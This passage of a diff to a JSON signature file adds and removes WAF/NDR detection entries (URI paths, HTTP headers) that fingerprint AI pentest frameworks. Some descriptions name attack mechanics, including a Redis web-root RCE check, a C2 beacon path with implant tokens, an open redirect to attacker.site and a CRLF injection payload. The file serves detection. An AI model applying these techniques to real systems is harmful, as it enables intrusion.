-      "fp_id": "AISIG-PATH-F702A868",
-      "entity_name": "breachweave [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/redis_test.php",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "First check page BreachWeave's redis-webroot-rce skill writes into a web root through Redis, then POSTs cmd=RCOK to it",
-      "noise_guard": "上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/m-sec-org/BreachWeave/blob/bc2d9502a2625c5ef354adc30243bd091341cc51/packages/core/src/config/skills/builtin/redis-webroot-rce/SKILL.md#L77",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "BreachWeave operators",
-        "framework": "breachweave",
-        "ioc_type": "uri_string",
-        "reported": "2026-10-09",
-        "reporter": "ThreatDefence review of the BreachWeave source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
       "fp_id": "AISIG-PATH-F7C48CBC",
       "entity_name": "clpz [uri_string]",
       "category": "AI_PENTEST_TOOL",
@@ -5791,90 +3408,6 @@
         "ioc_type": "uri_string",
         "reported": "2026-11-11",
         "reporter": "ThreatDefence review of the sapper-v2 source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-F8DDDEA6",
-      "entity_name": "neurosploit [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "/api/beacon",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "NeuroSploit C2 beacon check-in path (POST, ?format=sh for the bash beacon), always with the header X-Implant-Token",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/JoasASantos/NeuroSploit/blob/54d8e86039c0821017ced8c79e4fb9b55a9c4614/neurosploit-rs/crates/harness/src/c2/manager.rs#L297",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "NeuroSploit operators",
-        "framework": "neurosploit",
-        "ioc_type": "uri_string",
-        "reported": "2026-11-24",
-        "reporter": "ThreatDefence review of the NeuroSploit source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-PATH-FE2B6806",
-      "entity_name": "artemis [uri_string]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "API_PATH",
-      "match_mode": "contains",
-      "pattern": "next=https://attacker.site",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [
-        "T1595"
-      ],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "Open redirect example /nav?to=/logout&next=https://attacker.site in the ARTEMIS client-side-web prompt; a model may send it as written",
-      "noise_guard": "上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/Stanford-Trinity/ARTEMIS/blob/f309242d2a74493cd41aa3f8b02cec4d3fdd479d/codex-rs/core/client_side_web.md#L48",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "ARTEMIS operators",
-        "framework": "artemis",
-        "ioc_type": "uri_string",
-        "reported": "2025-12-31",
-        "reporter": "ThreatDefence review of the ARTEMIS source code",
         "review_by": ""
       },
       "status": "ACTIVE",
@@ -5989,166 +3522,6 @@
       "updated_at": "2026-12-29T11:16:50+08:00"
     },
     {
-      "fp_id": "AISIG-HDR-0105AF9A",
-      "entity_name": "zerosecurity [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "X-0-Request-ID",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Response header of a 0security console on every request that passes the host check, including the sign-in page",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/0sec-labs/0security/blob/eec0d4c74e8bba71a158ff1f8309c4565786f764/packages/cli/src/commands/dashboard.ts#L333",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "0security operators",
-        "framework": "zerosecurity",
-        "ioc_type": "http_header",
-        "reported": "2026-11-25",
-        "reporter": "ThreatDefence review of the 0security source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-HDR-0186CC3F",
-      "entity_name": "numasec [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "x-numasec-directory",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Request header a numasec client (numasec attach, numasec run --attach, the SDK) sends on POSTs to a numasec API server to select the working directory; GETs carry ?directory= instead. Renamed from OpenCode's x-opencode-directory",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/FrancescoStabile/numasec/blob/1237a2f3515aebbd5260383c7088aa0ea806b600/packages/sdk/src/v2/client.ts#L62",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "numasec operators",
-        "framework": "numasec",
-        "ioc_type": "http_header",
-        "reported": "2026-05-08",
-        "reporter": "ThreatDefence review of the numasec source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-HDR-14B76B15",
-      "entity_name": "pentesterflow [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "X-Pentesterflow-Token",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Token header of PentesterFlow's Burp bridge on 127.0.0.1:9999 (random per process); also X-Pentesterflow-Source. Loopback only (src/browser/server.ts:75-79,229)",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/PentesterFlow/agent/blob/0759d873a07350a70283c9751f7d136905f777c7/src/browser/server.ts#L78",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "PentesterFlow operators",
-        "framework": "pentesterflow",
-        "ioc_type": "http_header",
-        "reported": "2026-08-31",
-        "reporter": "ThreatDefence review of the PentesterFlow source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-HDR-1842F6D3",
-      "entity_name": "pentestswarm [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "X-PentestSwarm-Signature",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Signature header on Pentest Swarm AI webhook deliveries (internal/integrations/webhook/dispatcher.go)",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/Armur-Ai/Pentest-Swarm-AI",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Pentest Swarm AI operators",
-        "framework": "pentestswarm",
-        "ioc_type": "http_header",
-        "reported": "2026-11-23",
-        "reporter": "ThreatDefence review of the Pentest Swarm AI source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
       "fp_id": "AISIG-HDR-1F1B89F9",
       "entity_name": "pentest-copilot [http_header]",
       "category": "AI_PENTEST_TOOL",
@@ -6216,9 +3589,7 @@
       "source_id": "threatdefence-waf-signatures",
       "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
       "sources": [
-        "threatdefence-waf-signatures",
-        "threatdefence-agentic-iocs",
-        "stop-artex-iocs"
+        "threatdefence-waf-signatures"
       ],
       "extra": {
         "actor": "ARTEX operators",
@@ -6337,46 +3708,6 @@
       "updated_at": "2026-12-29T11:16:50+08:00"
     },
     {
-      "fp_id": "AISIG-HDR-3FB95FBC",
-      "entity_name": "decepticon [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "X-Decepticon-Eng",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Engagement header the Decepticon phisher skill tells the agent to put on every phishing lure so a SOC can tell an agreed test apart (X-Decepticon-Eng: <slug>). An instruction in the skill text, so the model may leave it out",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/BitterSecurity/Decepticon/blob/6b15092d2e0b41f2ef5af79a16333582cc3fb353/packages/decepticon/decepticon/skills/standard/phisher/SKILL.md#L65-L66",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Decepticon operators",
-        "framework": "decepticon",
-        "ioc_type": "http_header",
-        "reported": "2026-11-20",
-        "reporter": "ThreatDefence review of the Decepticon source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
       "fp_id": "AISIG-HDR-42E18230",
       "entity_name": "zerosecurity [http_header]",
       "category": "AI_PENTEST_TOOL",
@@ -6457,86 +3788,6 @@
       "updated_at": "2026-12-29T11:16:50+08:00"
     },
     {
-      "fp_id": "AISIG-HDR-5391FB61",
-      "entity_name": "vigilo [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "X-Note-Name",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Echo probe header on Vigilo's grey-box root fetch and every crawled page, with the value vigilo<8 hex><e>. The header name alone is not unique; pair it with the value",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/certeu/vigilo/blob/82c2d353abe6b6e639a958a3e719a8efb9f43ff3/src/greybox_web/tools/discovery.py#L37",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Vigilo operators",
-        "framework": "vigilo",
-        "ioc_type": "http_header",
-        "reported": "2026-11-25",
-        "reporter": "ThreatDefence review of the Vigilo source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-HDR-5534FC91",
-      "entity_name": "apex [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "X-Pensar-Client: cli",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "Header Apex sends to the Pensar Console API with X-Pensar-Client-Version and X-Pensar-Command. Over HTTPS: visible only with TLS inspection",
-      "noise_guard": "上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/pensarai/apex/blob/6e3c5488d1dcdc63b1c37fd207e65919873489e6/src/core/api/clientIdentity.ts#L15-L19",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Pensar Apex operators",
-        "framework": "apex",
-        "ioc_type": "http_header",
-        "reported": "2026-11-25",
-        "reporter": "ThreatDefence review of the Pensar Apex source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
       "fp_id": "AISIG-HDR-655E1D23",
       "entity_name": "clpz [http_header]",
       "category": "AI_PENTEST_TOOL",
@@ -6604,9 +3855,7 @@
       "source_id": "threatdefence-waf-signatures",
       "source_url": "https://raw.githubusercontent.com/ThreatDefence/agentic-attack-detections/main/waf/signatures.yaml",
       "sources": [
-        "threatdefence-waf-signatures",
-        "threatdefence-agentic-iocs",
-        "stop-artex-iocs"
+        "threatdefence-waf-signatures"
       ],
       "extra": {
         "actor": "ARTEX operators",
@@ -6677,46 +3926,6 @@
         "ioc_type": "http_header",
         "reported": "2026-09-21",
         "reporter": "ThreatDefence review of the Mergen source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-HDR-755D460F",
-      "entity_name": "breachweave [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "Agent-Token",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "Header BreachWeave's challenge client sends to the Tencent Cloud Hackathon platform API (/api/challenges, /api/start_challenge, /api/submit, /api/hint); the platform's protocol, so other teams' agents send it too",
-      "noise_guard": "上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/m-sec-org/BreachWeave/blob/bc2d9502a2625c5ef354adc30243bd091341cc51/packages/core/src/challenge/api-client.ts#L139",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "BreachWeave operators",
-        "framework": "breachweave",
-        "ioc_type": "http_header",
-        "reported": "2026-10-09",
-        "reporter": "ThreatDefence review of the BreachWeave source code",
         "review_by": ""
       },
       "status": "ACTIVE",
@@ -6805,46 +4014,6 @@
       "updated_at": "2026-12-29T11:16:50+08:00"
     },
     {
-      "fp_id": "AISIG-HDR-8779CF3F",
-      "entity_name": "nebula [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "X-Nebula-CSRF",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Header paired Nebula clients (browser workspace, nebula-chat) send to a core with the nebula_csrf cookie on writes",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/BerylliumSec/nebula/blob/409bf4f9f8b5d6e31ce952d58be72d9375224bba/src/nebula/v3/authentication.py#L223",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Nebula operators",
-        "framework": "nebula",
-        "ioc_type": "http_header",
-        "reported": "2026-11-25",
-        "reporter": "ThreatDefence review of the Nebula source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
       "fp_id": "AISIG-HDR-8D284C60",
       "entity_name": "neurosploit [http_header]",
       "category": "AI_PENTEST_TOOL",
@@ -6877,46 +4046,6 @@
         "ioc_type": "http_header",
         "reported": "2026-11-24",
         "reporter": "ThreatDefence review of the NeuroSploit source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-HDR-9450AAB6",
-      "entity_name": "pentest-harness [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "x-deepseek-harness-user-id",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Request header the Pentest Harness DeepSeek adapter sends to the model API with the anonymous user id from ~/.dsh/.anonymous-user-id, next to x-deepseek-harness-session-id. Inherited from the upstream dsh harness",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/S1N6H/pentest-harness/blob/4638f38082bdf37cea03ad151905c4bb8662f6e9/packages/llm/llm-deepseek/src/adapter.ts#L527",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "Pentest Harness operators",
-        "framework": "pentest-harness",
-        "ioc_type": "http_header",
-        "reported": "2026-09-11",
-        "reporter": "ThreatDefence review of the Pentest Harness source code",
         "review_by": ""
       },
       "status": "ACTIVE",
@@ -7000,86 +4129,6 @@
       "updated_at": "2026-12-29T11:16:50+08:00"
     },
     {
-      "fp_id": "AISIG-HDR-A2BBAD2C",
-      "entity_name": "openhack [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "X-OpenHack-Client: dashboard",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "Header the OpenHack v2 dashboard requires on every change request (loopback only)",
-      "noise_guard": "上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/openhackai/OpenHack/blob/f94e153c5e6cc55218692ff6827ca1ac4e17e6a9/src/server/security.ts#L22",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "OpenHack operators",
-        "framework": "openhack",
-        "ioc_type": "http_header",
-        "reported": "2026-11-23",
-        "reporter": "ThreatDefence review of the OpenHack source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-HDR-B2A89F38",
-      "entity_name": "nyxstrike [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "X-StingXSS-Crlf",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Header StingXSS tries to inject through CRLF sequences in parameters (payload stingxss<CRLF>X-StingXSS-Crlf: stingxss-crlf-detected)",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/CommonHuman-Lab/stingxss/blob/898a1288b362448b96310acfc163fd683b58af6f/stingxss/engine/checks/crlf.py#L18",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "NyxStrike operators",
-        "framework": "nyxstrike",
-        "ioc_type": "http_header",
-        "reported": "2026-06-01",
-        "reporter": "ThreatDefence review of the NyxStrike source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
       "fp_id": "AISIG-HDR-B484A340",
       "entity_name": "cyberstrikeai neurosploit [http_header]",
       "category": "AI_PENTEST_TOOL",
@@ -7112,166 +4161,6 @@
         "ioc_type": "http_header",
         "reported": "2026-11-21",
         "reporter": "ThreatDefence review of the CyberStrikeAI source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-HDR-BE20512B",
-      "entity_name": "sapper-v2 [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "BENCHMARK_TOKEN",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "ENRICH",
-      "description": "Auth header of the TSecBench contest Challenges API that the sapper-v2 arena client and entrypoints send to /openapi/v1/challenges. Any client of that contest platform sends it: an autonomous contest agent, not sapper-v2 alone",
-      "noise_guard": "上游置信度=LOW；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/N1nEmAn/sapper-v2/blob/7b75e6f1f5d5b4ae0c55878b0dd0994d9b08f1fb/lib/arena.py#L39-L40",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "sapper-v2 operators",
-        "framework": "sapper-v2",
-        "ioc_type": "http_header",
-        "reported": "2026-11-11",
-        "reporter": "ThreatDefence review of the sapper-v2 source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-HDR-CF26D4A0",
-      "entity_name": "cyberstrikeai [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "X-Session-Token",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Header CyberStrikeAI implants send next to X-Implant-Token, 64 hex characters per implant session (beacon.go.tmpl:376)",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/AIPentest/CyberStrikeAI",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "CyberStrikeAI operators",
-        "framework": "cyberstrikeai",
-        "ioc_type": "http_header",
-        "reported": "2026-11-21",
-        "reporter": "ThreatDefence review of the CyberStrikeAI source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-HDR-D188DE4F",
-      "entity_name": "cai [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "X-CAI-API-Key",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "MEDIUM",
-      "fp_risk": "MEDIUM",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
-      "soc_action": "HUNT",
-      "description": "Header carrying ALIAS_API_KEY or a session token to the CAI API backend (cai --api), renamable with CAI_API_KEY_HEADER (src/cai/api/app.py:129)",
-      "noise_guard": "上游置信度=MEDIUM；建议结合频度与上下文狩猎核查",
-      "source_id": "threatdefence-agentic-iocs",
-      "source_url": "https://github.com/aliasrobotics/cai/blob/6dc79257777f5f1c9500b4d2319935d34a47412e/src/cai/api/app.py#L129",
-      "sources": [
-        "threatdefence-agentic-iocs"
-      ],
-      "extra": {
-        "actor": "CAI operators",
-        "framework": "cai",
-        "ioc_type": "http_header",
-        "reported": "2026-08-22",
-        "reporter": "ThreatDefence review of the CAI source code",
-        "review_by": ""
-      },
-      "status": "ACTIVE",
-      "first_seen": "2026-12-29T11:16:50+08:00",
-      "last_verified": "2026-12-29T11:16:50+08:00",
-      "updated_at": "2026-12-29T11:16:50+08:00"
-    },
-    {
-      "fp_id": "AISIG-HDR-E40DF507",
-      "entity_name": "blitzstrike [http_header]",
-      "category": "AI_PENTEST_TOOL",
-      "feature_type": "HTTP_HEADER",
-      "match_mode": "contains",
-      "pattern": "X-HackerOne-Research",
-      "log_sources": [
-        "WAF_ACCESS",
-        "API_GATEWAY",
-        "NDR_HTTP"
-      ],
-      "intent_tier": "DUAL_USE",
-      "confidence": "LOW",
-      "fp_risk": "HIGH",
-      "mitre_attack": [],
-      "mitre_atlas": [
-        "AML.T0048"
-      ],
